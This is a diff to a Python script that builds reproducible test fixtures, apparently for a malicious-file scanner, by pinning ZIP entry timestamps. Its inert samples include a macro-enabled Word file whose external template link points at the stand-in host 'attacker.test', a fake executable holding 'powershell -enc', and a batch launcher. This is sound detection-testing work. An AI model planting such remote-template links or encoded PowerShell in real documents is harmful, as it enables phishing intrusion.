@@ -17,6 +17,26 @@ enable_utf8_console()
 OUT = Path(__file__).resolve().parent / "fixtures"
 OUT.mkdir(exist_ok=True)
 
+# A fixed timestamp for every ZIP entry. Passing a bare name to ``writestr``
+# makes zipfile stamp date_time from time.localtime(), so the same fixture gets
+# different bytes on every run. That is invisible until something embeds one in
+# a committed .eml and the sample no longer matches its own hash.
+_ZIP_EPOCH = (2026, 1, 14, 3, 22, 10)
+
+
+def zinfo(name: str) -> zipfile.ZipInfo:
+    """A ZipInfo with a fixed timestamp, deflate, and a pinned host system.
+
+    create_system is normally derived from sys.platform, which would make the
+    fixtures differ between Windows and Linux checkouts. 0 is the MS-DOS value
+    every real ZIP tool writes.
+    """
+    zi = zipfile.ZipInfo(name, date_time=_ZIP_EPOCH)
+    zi.compress_type = zipfile.ZIP_DEFLATED
+    zi.create_system = 0
+    zi.external_attr = 0o600 << 16
+    return zi
+
 
 def write(name: str, data: bytes) -> None:
     (OUT / name).write_bytes(data)
@@ -194,13 +214,13 @@ def make_docm() -> bytes:
     import io
     buf = io.BytesIO()
     with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
-        zf.writestr("[Content_Types].xml",
+        zf.writestr(zinfo("[Content_Types].xml"),
                     '<?xml version="1.0"?>'
                     '<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">'
                     '<Default Extension="xml" ContentType="application/xml"/>'
                     '<Override PartName="/word/document.xml" ContentType="application/vnd.ms-word.document.macroEnabled.main+xml"/>'
                     '</Types>')
-        zf.writestr("word/document.xml", """<?xml version="1.0"?>
+        zf.writestr(zinfo("word/document.xml"), """<?xml version="1.0"?>
 <w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"
  xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"
  xmlns:o="urn:schemas-microsoft-com:office:office">
@@ -211,18 +231,18 @@ def make_docm() -> bytes:
 <w:p><w:r><w:rPr><w:vanish/></w:rPr><w:t>hidden marker flag{DOCM_VANISH_42}</w:t></w:r></w:p>
 <w:p><w:r><w:object><o:OLEObject ProgID="Package" ShapeID="x"/></w:object></w:r></w:p>
 </w:body></w:document>""")
-        zf.writestr("word/settings.xml",
+        zf.writestr(zinfo("word/settings.xml"),
                     '<w:settings xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"'
                     ' xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships">'
                     '<w:attachedTemplate r:id="rId7"/></w:settings>')
-        zf.writestr("word/_rels/settings.xml.rels",
+        zf.writestr(zinfo("word/_rels/settings.xml.rels"),
                     '<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
                     '<Relationship Id="rId7" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate"'
                     ' Target="https://attacker.test/template.dotm" TargetMode="External"/>'
                     '</Relationships>')
-        zf.writestr("word/vbaProject.bin", bytes(range(256)) * 4)
-        zf.writestr("word/embeddings/oleObject1.bin", bytes(range(128)))
-        zf.writestr("docProps/core.xml",
+        zf.writestr(zinfo("word/vbaProject.bin"), bytes(range(256)) * 4)
+        zf.writestr(zinfo("word/embeddings/oleObject1.bin"), bytes(range(128)))
+        zf.writestr(zinfo("docProps/core.xml"),
                     '<?xml version="1.0"?><cp:coreProperties '
                     'xmlns:cp="http://schemas.openxmlformats.org/package/2006/metadata/core-properties"'
                     ' xmlns:dc="http://purl.org/dc/elements/1.1/">'
@@ -267,8 +287,8 @@ def make_zip_with_exe() -> bytes:
     exe = make_pe(strings=["MZ fake", "kernel32.dll", "powershell -enc QUJD"])
     buf = io.BytesIO()
     with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
-        zf.writestr("setup.exe", exe)
-        zf.writestr("readme.txt", "flag{ZIP_NESTED_EXE_88d1}\n" + "A"*50)
+        zf.writestr(zinfo("setup.exe"), exe)
+        zf.writestr(zinfo("readme.txt"), "flag{ZIP_NESTED_EXE_88d1}\n" + "A"*50)
     return buf.getvalue()
 
 
@@ -277,8 +297,8 @@ def make_wrapper_zip() -> bytes:
     import io
     buf = io.BytesIO()
     with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
-        zf.writestr("setup.exe", make_pe(strings=["MZ fake", "kernel32.dll"]))
-        zf.writestr("run.bat", "@echo off\r\nstart setup.exe\r\n")
+        zf.writestr(zinfo("setup.exe"), make_pe(strings=["MZ fake", "kernel32.dll"]))
+        zf.writestr(zinfo("run.bat"), "@echo off\r\nstart setup.exe\r\n")
     return buf.getvalue()
 
 
